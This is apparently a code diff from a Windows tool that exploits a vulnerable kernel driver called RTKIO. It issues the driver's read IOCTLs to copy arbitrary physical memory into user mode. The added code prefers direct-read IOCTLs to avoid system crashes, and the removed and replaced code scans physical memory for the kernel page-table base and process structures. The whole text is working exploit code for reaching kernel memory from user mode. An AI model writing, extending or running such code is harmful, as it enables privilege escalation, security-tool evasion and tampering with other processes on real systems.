@@ -1500,6 +1500,63 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
             }
         }
 
+        /* Carbon: try direct read IOCTLs FIRST (no MmMapIoSpace = no PFN_LIST_CORRUPT) */
+        {
+            /* GetPhysLong 8-byte address variant */
+            ULONG_PTR daddr = pa;
+            ULONG dval = 0;
+            if (DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &daddr,sizeof(daddr), &dval,sizeof(dval), &ret, NULL)) {
+                BYTE *dst = (BYTE*)buf;
+                ULONG done = 0, chunk = (sz<4)?sz:4;
+                RtlCopyMemory(dst, &dval, chunk); done += chunk;
+                BOOL ok = TRUE;
+                while (done < sz) {
+                    daddr = pa + done; dval = 0;
+                    if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &daddr,sizeof(daddr), &dval,sizeof(dval), &ret, NULL)) { ok=FALSE; break; }
+                    chunk = ((sz-done)<4)?(sz-done):4;
+                    RtlCopyMemory(dst+done, &dval, chunk); done += chunk;
+                }
+                if (ok) {
+                    if(g_PhysDbg) LogOk(L"RTKIO direct-first: GetPhysLong(8) OK PA=%llX", (ULONG64)pa);
+                    g_RtkioMapIoctl = 7; return TRUE;
+                }
+            }
+            /* GetPhysLong 4-byte address variant */
+            ULONG daddr32 = (ULONG)pa;
+            dval = 0;
+            if (DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &daddr32,sizeof(daddr32), &dval,sizeof(dval), &ret, NULL)) {
+                BYTE *dst = (BYTE*)buf;
+                ULONG done = 0, chunk = (sz<4)?sz:4;
+                RtlCopyMemory(dst, &dval, chunk); done += chunk;
+                BOOL ok = TRUE;
+                while (done < sz) {
+                    daddr32 = (ULONG)(pa + done); dval = 0;
+                    if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &daddr32,sizeof(daddr32), &dval,sizeof(dval), &ret, NULL)) { ok=FALSE; break; }
+                    chunk = ((sz-done)<4)?(sz-done):4;
+                    RtlCopyMemory(dst+done, &dval, chunk); done += chunk;
+                }
+                if (ok) {
+                    if(g_PhysDbg) LogOk(L"RTKIO direct-first: GetPhysLong(4) OK PA=%llX", (ULONG64)pa);
+                    g_RtkioMapIoctl = 8; return TRUE;
+                }
+            }
+            /* Direct read buffer (struct addr+size) */
+            {
+                BYTE *drdBuf = (BYTE*)VirtualAlloc(NULL, mapSz, MEM_COMMIT, PAGE_READWRITE);
+                if (drdBuf) {
+                    RTKIO_MAP_IN drin = { pa, sz };
+                    if (DeviceIoControl(g_hDev, IOCTL_RTKIO_READ, &drin,sizeof(drin), drdBuf,mapSz, &ret, NULL) && ret >= sz) {
+                        RtlCopyMemory(buf, drdBuf, sz);
+                        VirtualFree(drdBuf, 0, MEM_RELEASE);
+                        if(g_PhysDbg) LogOk(L"RTKIO direct-first: buffer read OK PA=%llX", (ULONG64)pa);
+                        g_RtkioMapIoctl = 3; return TRUE;
+                    }
+                    VirtualFree(drdBuf, 0, MEM_RELEASE);
+                }
+            }
+        }
+
+        /* Fallback: MmMapIoSpace variants (PFN risk — only if direct IOCTLs failed) */
         /* Strategy 0: EXACT sizes from driver binary (in=16, out=8) */
         {
             struct { ULONG_PTR PhysAddr; ULONG MapSize; ULONG Pad; } mapIn = { alignPA, mapSz, 0 };
@@ -2068,60 +2125,7 @@ static ULONG_PTR FindDTB(void)
     }
     LogInfo(L"DTB: common addresses failed (%lu tested)", tested);
 
-    /* RTKIO: MAP large chunks and scan for self-referencing PML4 (minimizes MAP calls).
-       Each chunk = 1 MAP call, scan all pages within via direct memory access. */
-    if (g_VulnType == VULN_RTKIO) {
-        #define DTB_CHUNK (256 * 1024)
-        #define DTB_SCAN_END 0x8000000ULL
-        ULONG chunks = (ULONG)((DTB_SCAN_END - 0x100000 + DTB_CHUNK - 1) / DTB_CHUNK);
-        LogInfo(L"DTB: RTKIO large-MAP scan (1MB-%lluMB, %lu chunks of %luKB)...",
-            (ULONG64)(DTB_SCAN_END >> 20), chunks, (ULONG)(DTB_CHUNK >> 10));
-        ULONG mapCalls = 0, dtbCands = 0;
-        for (ULONG_PTR base = 0x100000; base < DTB_SCAN_END; base += DTB_CHUNK) {
-            ULONG_PTR va = MapPhysRegion(base, DTB_CHUNK);
-            mapCalls++;
-            if (!va) {
-                if (mapCalls <= 5) LogInfo(L"DTB: chunk %llX MAP failed, skipping", (ULONG64)base);
-                continue;
-            }
-            ULONG pagesInChunk = DTB_CHUNK / 0x1000;
-            for (ULONG p = 0; p < pagesInChunk; p++) {
-                ULONG_PTR pagePA = base + (ULONG_PTR)p * 0x1000;
-                PULONG_PTR pml4 = (PULONG_PTR)(va + (ULONG_PTR)p * 0x1000);
-                int kernelPresent = 0;
-                BOOL selfRef = FALSE;
-                __try {
-                    for (int i = 256; i < 512; i++) {
-                        ULONG_PTR e = pml4[i];
-                        if (e & 1) {
-                            kernelPresent++;
-                            if ((e & 0x000FFFFFFFFFF000ULL) == pagePA) selfRef = TRUE;
-                        }
-                    }
-                } __except(EXCEPTION_EXECUTE_HANDLER) { continue; }
-                if (!selfRef || kernelPresent < 20) continue;
-                if (g_NtBase) {
-                    ULONG idx = (ULONG)((g_NtBase >> 39) & 0x1FF);
-                    __try { if (!(pml4[idx] & 1)) continue; }
-                    __except(EXCEPTION_EXECUTE_HANDLER) { continue; }
-                }
-                dtbCands++;
-                LogInfo(L"DTB: candidate PA=%llX (self-ref, %d kernel entries)", (ULONG64)pagePA, kernelPresent);
-                if (ValidateDTB(pagePA)) {
-                    UnmapPhysRegion(va, DTB_CHUNK);
-                    LogOk(L"DTB found via large-MAP at %llX (%lu chunks mapped, %lu candidates)",
-                        (ULONG64)pagePA, mapCalls, dtbCands);
-                    return pagePA;
-                }
-            }
-            UnmapPhysRegion(va, DTB_CHUNK);
-        }
-        LogFail(L"DTB: RTKIO large-MAP failed (%lu chunks, %lu candidates, scanned to %lluMB)",
-            mapCalls, dtbCands, (ULONG64)(DTB_SCAN_END >> 20));
-        return 0;
-    }
-
-    LogInfo(L"DTB: scanning physical memory (safe driver: MAP+UNMAP)...");
+    LogInfo(L"DTB: scanning physical memory via PhysRead (no MmMapIoSpace)...");
 
     /* Strategy 2: scan physical memory via PhysRead — read each 4KB page into local buffer,
        scan for EPROCESS DTB-like values at offset 0x28 from every 8-byte boundary. */
